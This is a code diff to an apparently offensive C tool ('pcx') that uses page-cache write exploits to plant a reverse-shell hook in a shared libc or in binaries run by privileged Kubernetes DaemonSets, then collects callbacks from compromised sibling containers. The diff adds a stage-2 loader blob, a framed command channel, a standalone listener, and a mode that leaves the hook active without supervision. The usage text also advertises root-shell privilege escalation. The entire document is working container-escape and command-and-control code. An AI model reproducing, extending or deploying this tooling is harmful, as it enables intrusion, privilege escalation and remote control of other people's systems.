@@ -47,6 +47,7 @@
 #include <unistd.h>
 
 #include "hook_blob.h"
+#include "stub_blob.h"
 #include "revshell_blob.h"
 #include "dirtyfrag_write4.h"
 
@@ -998,8 +999,7 @@ static int build_hook_blob(const struct layout *L, uint32_t ip_le, uint16_t port
     memcpy(out + o_jmp, &d, 4);
 
     memcpy(out + o_ip, &ip_le, 4);
-    memcpy(out + o_port, &port_be, 2);
-    return 0;
+    memcpy(out + o_port, &port_be, 2);    return 0;
 }
 
 /* ------------------------------------------------------------------ */
@@ -1147,7 +1147,7 @@ struct k8s_entry {
     uint64_t off;
     uint32_t len;
     uint32_t reserved;
-    uint8_t orig[256];
+    uint8_t orig[512];
 };
 
 struct k8s_backup {
@@ -1222,8 +1222,11 @@ struct sess {
     int uid;
     unsigned long long capeff;
     int privileged;
-    char lbuf[512];
-    size_t llen;
+    /* framed protocol state (see stub.c) */
+    int pstate;            /* 0 = expect u32 len, 1 = expect payload, 2 = expect s32 status */
+    uint32_t plen;         /* payload length being received */
+    size_t phave;
+    char pbuf[16384];
 };
 
 static struct sess g_sess[PCX_MAX_SESS];
@@ -1254,52 +1257,87 @@ static void log_session_list(void)
     }
 }
 
-/* Feed session output through a per-session line buffer. Internal probe
- * lines (UID=/GID=/CAPEFF=) are consumed to detect privileged containers. */
-static void sess_feed(struct sess *s, const char *data, size_t n)
+/* Framed session protocol (stub.c):
+ *   mgr -> stub:  <u32 len><cmd>              (len 0 -> exit)
+ *   stub -> mgr:  (<u32 len><out>)* <u32 0> <s32 status>
+ * Output is printed line-by-line with the session label. */
+static void sess_out_line(struct sess *s, const char *p, size_t n)
 {
-    for (size_t i = 0; i < n; i++) {
-        char c = data[i];
-        if (s->llen < sizeof(s->lbuf) - 1)
-            s->lbuf[s->llen++] = c;
-        if (c == '\n' || s->llen >= sizeof(s->lbuf) - 1) {
-            s->lbuf[s->llen] = 0;
-            size_t l = s->llen;
-            while (l && (s->lbuf[l - 1] == '\n' || s->lbuf[l - 1] == '\r'))
-                s->lbuf[--l] = 0;
-            if (strncmp(s->lbuf, "UID=", 4) == 0) {
-                s->uid = atoi(s->lbuf + 4);
-            } else if (strncmp(s->lbuf, "GID=", 4) == 0) {
-                /* ignore */
-            } else if (strncmp(s->lbuf, "CAPEFF=", 7) == 0) {
-                s->capeff = strtoull(s->lbuf + 7, NULL, 16);
-                s->privileged = capeff_is_privileged(s->capeff);
-                if (s->privileged) {
-                    fprintf(stderr, "%s%s[%s] *** PRIVILEGED CONTAINER *** uid=%d CapEff=0x%llx%s\n",
-                            C_BOLD, C_RED, s->label, s->uid, s->capeff, C_RESET);
-                } else {
-                    fprintf(stderr, "[%s] uid=%d CapEff=0x%llx (not privileged)\n",
-                            s->label, s->uid, s->capeff);
-                }
-            } else if (s->lbuf[0]) {
-                fprintf(stderr, "[%s] %s\n", s->label, s->lbuf);
+    if (n) fprintf(stderr, "%s[%s]%s %.*s\n", C_CYAN, s->label, C_RESET, (int)n, p);
+}
+
+static void sess_frame(struct sess *s, const char *data, size_t n)
+{
+    static char line[16384];
+    size_t i = 0;
+    while (i < n) {
+        if (s->pstate == 0) {
+            size_t need = 4 - s->phave;
+            size_t take = need < n - i ? need : n - i;
+            memcpy(s->pbuf + s->phave, data + i, take);
+            s->phave += take; i += take;
+            if (s->phave < 4) return;
+            uint32_t v;
+            memcpy(&v, s->pbuf, 4);
+            s->phave = 0;
+            if (v == 0) { s->pstate = 2; }
+            else {
+                if (v > sizeof(s->pbuf)) v = sizeof(s->pbuf);
+                s->plen = v; s->pstate = 1;
             }
-            s->llen = 0;
+        } else if (s->pstate == 1) {
+            size_t need = s->plen - s->phave;
+            size_t take = need < n - i ? need : n - i;
+            memcpy(s->pbuf + s->phave, data + i, take);
+            s->phave += take; i += take;
+            if (s->phave < s->plen) return;
+            size_t l = 0;
+            for (size_t k = 0; k <= s->phave; k++) {
+                if (k == s->phave || s->pbuf[k] == '\n') {
+                    size_t ln = k - l;
+                    if (ln && s->pbuf[l + ln - 1] == '\r') ln--;
+                    if (ln > sizeof(line) - 1) ln = sizeof(line) - 1;
+                    memcpy(line, s->pbuf + l, ln); line[ln] = 0;
+                    sess_out_line(s, line, ln);
+                    l = k + 1;
+                }
+            }
+            s->phave = 0; s->pstate = 0;
+        } else {
+            size_t need = 4 - s->phave;
+            size_t take = need < n - i ? need : n - i;
+            memcpy(s->pbuf + s->phave, data + i, take);
+            s->phave += take; i += take;
+            if (s->phave < 4) return;
+            int32_t st;
+            memcpy(&st, s->pbuf, 4);
+            s->phave = 0; s->pstate = 0;
+            if (WIFEXITED(st))
+                fprintf(stderr, "%s[*]%s [%s] exit %d\n", C_BOLD, C_RESET, s->label, WEXITSTATUS(st));
+            else
+                fprintf(stderr, "%s[*]%s [%s] signal %d\n", C_BOLD, C_RESET, s->label, WTERMSIG(st));
         }
     }
 }
 
+static void send_cmd_fd(int fd, const char *cmd, size_t len)
+{
+    uint32_t l = (uint32_t)len;
+    send_full(fd, &l, 4, MSG_NOSIGNAL);
+    send_full(fd, cmd, len, MSG_NOSIGNAL);
+}
+
 static void send_to_targets(const char *cmd)
 {
-    char line[1024];
-    snprintf(line, sizeof(line), "%s\n", cmd);
+    size_t len = strlen(cmd);
+    if (len > 8000) { fprintf(stderr, "[-] command too long\n"); return; }
     if (g_target >= 0 && g_target < g_nsess) {
-        (void)send(g_sess[g_target].fd, line, strlen(line), MSG_NOSIGNAL);
-        fprintf(stderr, "[*] -> [%d] %s\n", g_target + 1, cmd);
+        send_cmd_fd(g_sess[g_target].fd, cmd, len);
+        fprintf(stderr, "%s[*]%s -> [%d] %s\n", C_BOLD, C_RESET, g_target + 1, cmd);
     } else {
         for (int i = 0; i < g_nsess; i++)
-            (void)send(g_sess[i].fd, line, strlen(line), MSG_NOSIGNAL);
-        fprintf(stderr, "[*] -> all (%d): %s\n", g_nsess, cmd);
+            send_cmd_fd(g_sess[i].fd, cmd, len);
+        fprintf(stderr, "%s[*]%s -> all (%d): %s\n", C_BOLD, C_RESET, g_nsess, cmd);
     }
 }
 
@@ -1418,8 +1456,8 @@ static int run_manager(int lfd, int max_sess, const char *libc_opt, const char *
 
         for (int i = 0; i < g_nsess; i++) {
             if (FD_ISSET(g_sess[i].fd, &rfds)) {
-                char buf[2048];
-                ssize_t n = recv(g_sess[i].fd, buf, sizeof(buf) - 1, 0);
+                char buf[4096];
+                ssize_t n = recv(g_sess[i].fd, buf, sizeof(buf), 0);
                 prompt_interrupt();
                 if (n <= 0) {
                     fprintf(stderr, "[*] session closed: %s\n", g_sess[i].label);
@@ -1430,8 +1468,7 @@ static int run_manager(int lfd, int max_sess, const char *libc_opt, const char *
                     i--;
                     continue;
                 }
-                buf[n] = 0;
-                sess_feed(&g_sess[i], buf, (size_t)n);
+                sess_frame(&g_sess[i], buf, (size_t)n);
                 need_prompt = 1;
             }
         }
@@ -1443,13 +1480,32 @@ static int run_manager(int lfd, int max_sess, const char *libc_opt, const char *
             if (fd < 0) continue;
             prompt_interrupt();
             need_prompt = 1;
-            struct timeval tv = { 3, 0 };
+            struct timeval tv = { 5, 0 };
             setsockopt(fd, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
-            char label[65];
-            memset(label, 0, sizeof(label));
-            ssize_t n = recv(fd, label, 65, MSG_WAITALL);
-            if (n <= 0) { close(fd); continue; }
-            label[64] = 0;
+            setsockopt(fd, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof(tv));
+            /* stage-2: the cave loader is waiting for the blob */
+            {
+                uint32_t sl = (uint32_t)stub_blob_len;
+                if (send_full(fd, &sl, 4, MSG_NOSIGNAL) < 0 ||
+                    send_full(fd, stub_blob, stub_blob_len, MSG_NOSIGNAL) < 0) { close(fd); continue; }
+            }
+            char hdr[512];
+            size_t hl = 0;
+            int lines = 0;
+            while (lines < 4 && hl < sizeof(hdr) - 1) {
+                ssize_t r = recv(fd, hdr + hl, 1, 0);
+                if (r <= 0) break;
+                if (hdr[hl] == '\n') lines++;
+                hl++;
+            }
+            hdr[hl] = 0;
+            if (lines < 4 || strncmp(hdr, "PCX1\n", 5) != 0) { close(fd); continue; }
+            char *f1 = hdr + 5, *f2 = strchr(f1, '\n'), *f3 = f2 ? strchr(f2 + 1, '\n') : NULL, *f4 = f3 ? strchr(f3 + 1, '\n') : NULL;
+            if (!f2 || !f3 || !f4) { close(fd); continue; }
+            *f2 = 0; *f3 = 0; *f4 = 0;
+            const char *label = f1;
+            int uid = atoi(f2 + 1);           /* line 3: Uid values */
+            unsigned long long capeff = strtoull(f3 + 1, NULL, 16); /* line 4: CapEff */
             char ip[32];
             inet_ntop(AF_INET, &peer.sin_addr, ip, sizeof(ip));
             int dup = 0;
@@ -1468,20 +1524,21 @@ static int run_manager(int lfd, int max_sess, const char *libc_opt, const char *
             }
             memset(&g_sess[g_nsess], 0, sizeof(g_sess[g_nsess]));
             g_sess[g_nsess].fd = fd;
-            g_sess[g_nsess].uid = -1;
+            g_sess[g_nsess].uid = uid;
+            g_sess[g_nsess].capeff = capeff;
+            g_sess[g_nsess].privileged = capeff_is_privileged(capeff);
             snprintf(g_sess[g_nsess].label, sizeof(g_sess[g_nsess].label), "%s", label);
             snprintf(g_sess[g_nsess].ip, sizeof(g_sess[g_nsess].ip), "%s", ip);
             g_nsess++;
             fprintf(stderr, "[mgr] SESSION %d accepted container=%s peer=%s (active=%d/%d)\n",
                     g_nsess, label, ip, g_nsess, max_sess);
-            const char *probe =
-                "echo PCX_READY; "
-                "id 2>/dev/null || /bin/busybox id 2>/dev/null; "
-                "while read k v r; do case \"$k\" in "
-                "\"Uid:\") echo UID=$v;; \"Gid:\") echo GID=$v;; "
-                "\"CapEff:\") echo CAPEFF=$v;; esac; done < /proc/self/status; "
-                "hostname 2>/dev/null || /bin/busybox hostname 2>/dev/null\n";
-            (void)send(fd, probe, strlen(probe), MSG_NOSIGNAL);
+            if (g_sess[g_nsess - 1].privileged) {
+                fprintf(stderr, "%s%s[%s] *** PRIVILEGED CONTAINER *** uid=%d CapEff=0x%llx%s\n",
+                        C_BOLD, C_RED, label, uid, capeff, C_RESET);
+            } else {
+                fprintf(stderr, "%s[%s]%s uid=%d CapEff=0x%llx (not privileged)\n",
+                        C_BOLD, label, C_RESET, uid, capeff);
+            }
         }
 
         if (watch_stdin && FD_ISSET(0, &rfds)) {
@@ -1753,7 +1810,9 @@ static int cmd_inject(int argc, char **argv)
 {
     const char *libc_opt = NULL, *backend_opt = "auto", *lhost = NULL;
     int lport = PCX_DEFAULT_PORT, max_sess = PCX_DEFAULT_MAX;
+    int no_manager = 0; /* --no-manager: write hook, keep it, exit (restore with `pcx restore`) */
     for (int i = 0; i < argc; i++) {
+        if (strcmp(argv[i], "--no-manager") == 0) no_manager = 1;
         if (strcmp(argv[i], "--libc") == 0 && i + 1 < argc) libc_opt = argv[++i];
         else if (strcmp(argv[i], "--backend") == 0 && i + 1 < argc) backend_opt = argv[++i];
         else if (strcmp(argv[i], "--lhost") == 0 && i + 1 < argc) lhost = argv[++i];
@@ -1790,18 +1849,21 @@ static int cmd_inject(int argc, char **argv)
     uint16_t port_be = port_to_be(lport);
     L.ip_le = ip_le; L.port_be = port_be;
 
-    /* bind/listen BEFORE hook goes live */
-    int lfd = socket(AF_INET, SOCK_STREAM, 0);
-    if (lfd < 0) die("socket");
-    int one = 1;
-    setsockopt(lfd, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one));
-    struct sockaddr_in sa;
-    memset(&sa, 0, sizeof(sa));
-    sa.sin_family = AF_INET;
-    sa.sin_addr.s_addr = htonl(INADDR_ANY);
-    sa.sin_port = htons((uint16_t)lport);
-    if (bind(lfd, (struct sockaddr *)&sa, sizeof(sa)) < 0) die("bind");
-    if (listen(lfd, 128) < 0) die("listen");
+    /* bind/listen BEFORE hook goes live (skipped in --no-manager mode) */
+    int lfd = -1;
+    if (!no_manager) {
+        lfd = socket(AF_INET, SOCK_STREAM, 0);
+        if (lfd < 0) die("socket");
+        int one = 1;
+        setsockopt(lfd, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one));
+        struct sockaddr_in sa;
+        memset(&sa, 0, sizeof(sa));
+        sa.sin_family = AF_INET;
+        sa.sin_addr.s_addr = htonl(INADDR_ANY);
+        sa.sin_port = htons((uint16_t)lport);
+        if (bind(lfd, (struct sockaddr *)&sa, sizeof(sa)) < 0) die("bind");
+        if (listen(lfd, 128) < 0) die("listen");
+    }
 
     g_backend = choose_backend(backend_opt);
     if (!g_backend) {
@@ -1864,8 +1926,51 @@ static int cmd_inject(int argc, char **argv)
     }
     close(L.fd);
     g_hook_active = 1;
+    if (no_manager) {
+        g_hook_active = 0; /* hook stays; caller restores with `pcx restore` */
+        fprintf(stderr, "[+] hook active (callbacks -> %s:%d). No manager started.\n"
+                        "[*] hook left in place; run 'pcx restore' from this container to remove it.\n",
+                lhost, lport);
+        return 0;
+    }
     fprintf(stderr, "[+] hook active. Waiting for sibling containers (Ctrl-C / 'quit' restores libc automatically).\n");
     return run_manager(lfd, max_sess, libc_opt, backend_name(g_backend));
+}
+
+/* Standalone manager: listen for hook callbacks without touching any libc.
+ * Run this in a container that does NOT share the hooked libc (e.g. alpine),
+ * so the manager's own pod never calls back and never gets REJECT-stormed. */
+static int cmd_listen(int argc, char **argv)
+{
+    int lport = PCX_DEFAULT_PORT, max_sess = PCX_DEFAULT_MAX;
+    for (int i = 0; i < argc; i++) {
+        if (strcmp(argv[i], "--lport") == 0 && i + 1 < argc) lport = atoi(argv[++i]);
+        else if (strcmp(argv[i], "--max") == 0 && i + 1 < argc) max_sess = atoi(argv[++i]);
+    }
+    if (max_sess < 1) max_sess = 1;
+    if (max_sess > PCX_MAX_SESS) max_sess = PCX_MAX_SESS;
+    g_stop = 0;
+    signal(SIGINT, on_stop_signal);
+    signal(SIGTERM, on_stop_signal);
+
+    int lfd = socket(AF_INET, SOCK_STREAM, 0);
+    if (lfd < 0) die("socket");
+    int one = 1;
+    setsockopt(lfd, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one));
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sin_family = AF_INET;
+    sa.sin_addr.s_addr = htonl(INADDR_ANY);
+    sa.sin_port = htons((uint16_t)lport);
+    if (bind(lfd, (struct sockaddr *)&sa, sizeof(sa)) < 0) die("bind");
+    if (listen(lfd, 128) < 0) die("listen");
+    char ip[64] = {0};
+    if (local_ipv4(ip, sizeof(ip)) == 0)
+        fprintf(stderr, "[*] pcx listen: lhost=%s lport=%d max=%d\n", ip, lport, max_sess);
+    else
+        fprintf(stderr, "[*] pcx listen: 0.0.0.0:%d max=%d\n", lport, max_sess);
+    fprintf(stderr, "[*] inject elsewhere with: pcx inject --no-manager --lhost <this-ip> --lport %d\n", lport);
+    return run_manager(lfd, max_sess, NULL, NULL);
 }
 
 /* ------------------------------------------------------------------ */
@@ -2150,12 +2255,13 @@ static int cmd_k8s(int argc, char **argv)
 {
     const char *backend_opt = "auto", *lhost = NULL;
     const char *targets[K8S_MAX_TARGETS];
-    int ntargets = 0, lport = 0, max_sess = 16, restore = 0; /* lport 0 = auto free port */
+    int ntargets = 0, lport = 0, max_sess = 16, restore = 0, no_manager = 0; /* lport 0 = auto free port */
     for (int i = 0; i < argc; i++) {
         if (strcmp(argv[i], "--backend") == 0 && i + 1 < argc) backend_opt = argv[++i];
         else if (strcmp(argv[i], "--lhost") == 0 && i + 1 < argc) lhost = argv[++i];
         else if (strcmp(argv[i], "--lport") == 0 && i + 1 < argc) lport = atoi(argv[++i]);
         else if (strcmp(argv[i], "--max") == 0 && i + 1 < argc) max_sess = atoi(argv[++i]);
+        else if (strcmp(argv[i], "--no-manager") == 0) no_manager = 1;
         else if (strcmp(argv[i], "--target") == 0 && i + 1 < argc) {
             if (ntargets < K8S_MAX_TARGETS) targets[ntargets++] = argv[++i];
         } else if (strcmp(argv[i], "--restore") == 0) restore = 1;
@@ -2194,7 +2300,7 @@ static int cmd_k8s(int argc, char **argv)
     if (listen(lfd, 128) < 0) { perror("listen"); close(lfd); return 1; }
 
     uint16_t port_be = port_to_be(actual_port);
-    uint8_t payload[256];
+    uint8_t payload[512];
     if (build_k8s_payload(ip_le, port_be, payload, sizeof(payload)) < 0) { close(lfd); return 1; }
 
     /* stale backup handling */
@@ -2255,7 +2361,7 @@ static int cmd_k8s(int argc, char **argv)
             close(tfd);
             continue;
         }
-        uint8_t orig[256];
+        uint8_t orig[512];
         if (pread_full(tfd, orig, revshell_blob_len, eoff) < 0) { close(tfd); continue; }
         close(tfd);
         if (memcmp(orig, payload, revshell_blob_len) == 0) {
@@ -2319,6 +2425,12 @@ static int cmd_k8s(int argc, char **argv)
     signal(SIGINT, on_stop_signal);
     signal(SIGTERM, on_stop_signal);
     g_k8s_active = 1;
+    if (no_manager) {
+        g_k8s_active = 0; /* leave patches in place; undo with 'pcx k8s --restore' */
+        close(lfd);
+        fprintf(stderr, "[*] patched %u target(s); no manager started. Undo with 'pcx k8s --restore'.\n", kb.count);
+        return 0;
+    }
     fprintf(stderr, "[+] patched %u target(s). Waiting for the privileged DaemonSet to execute one "
                     "(Ctrl-C / 'quit' restores targets automatically).\n", kb.count);
     return run_manager(lfd, max_sess, NULL, backend_name(g_backend));
@@ -2332,13 +2444,18 @@ static void usage(void)
         "  pcx probe   [--libc PATH]\n"
         "  pcx inject  [--libc PATH] [--backend auto|dirtywrap|afalg|dirtyfrag]\n"
         "              [--lhost IP] [--lport PORT] [--max N] [--backup PATH] [--quiet]\n"
+        "              [--no-manager]  write the hook and exit (no console); hook stays until\n"
+        "                              'pcx restore'. Pair with 'pcx listen' in another pod.\n"
+        "  pcx listen  [--lport PORT] [--max N] [--quiet]\n"
+        "              standalone manager for --no-manager injections (run in a pod that\n"
+        "              does not share the hooked libc)\n"
         "  pcx restore [--libc PATH] [--backend auto|dirtywrap|afalg|dirtyfrag] [--backup PATH] [--force]\n"
         "              [--clean CLEAN_LIBC]   rebuild backup from a clean copy if backup was lost\n"
         "  pcx lpe     [--target PATH] [--backend auto|dirtywrap|afalg|dirtyfrag]\n"
         "              [--no-exec] [--restore]\n"
         "              overwrite a setuid-root ELF's entry point in page cache (original LPE);\n"
         "              restores the original bytes after the spawned root shell exits\n"
-        "  pcx k8s     [--target PATH]... [--lhost IP] [--lport PORT] [--max 16]\n"
+        "  pcx k8s     [--target PATH]... [--lhost IP] [--lport PORT] [--max 16] [--no-manager]\n"
         "              [--backend auto|dirtywrap|afalg|dirtyfrag] [--restore]\n"
         "              --lhost defaults to this container/pod IPv4, --lport to a free port\n"
         "              patch binaries executed by privileged DaemonSets in shared image layers\n"
@@ -2358,6 +2475,7 @@ int main(int argc, char **argv)
     if (argc < 2) { usage(); return 1; }
     if (strcmp(argv[1], "probe") == 0) return cmd_probe(argc - 2, argv + 2);
     if (strcmp(argv[1], "inject") == 0) return cmd_inject(argc - 2, argv + 2);
+    if (strcmp(argv[1], "listen") == 0) return cmd_listen(argc - 2, argv + 2);
     if (strcmp(argv[1], "lpe") == 0) return cmd_lpe(argc - 2, argv + 2);
     if (strcmp(argv[1], "k8s") == 0) return cmd_k8s(argc - 2, argv + 2);
     if (strcmp(argv[1], "restore") == 0) {
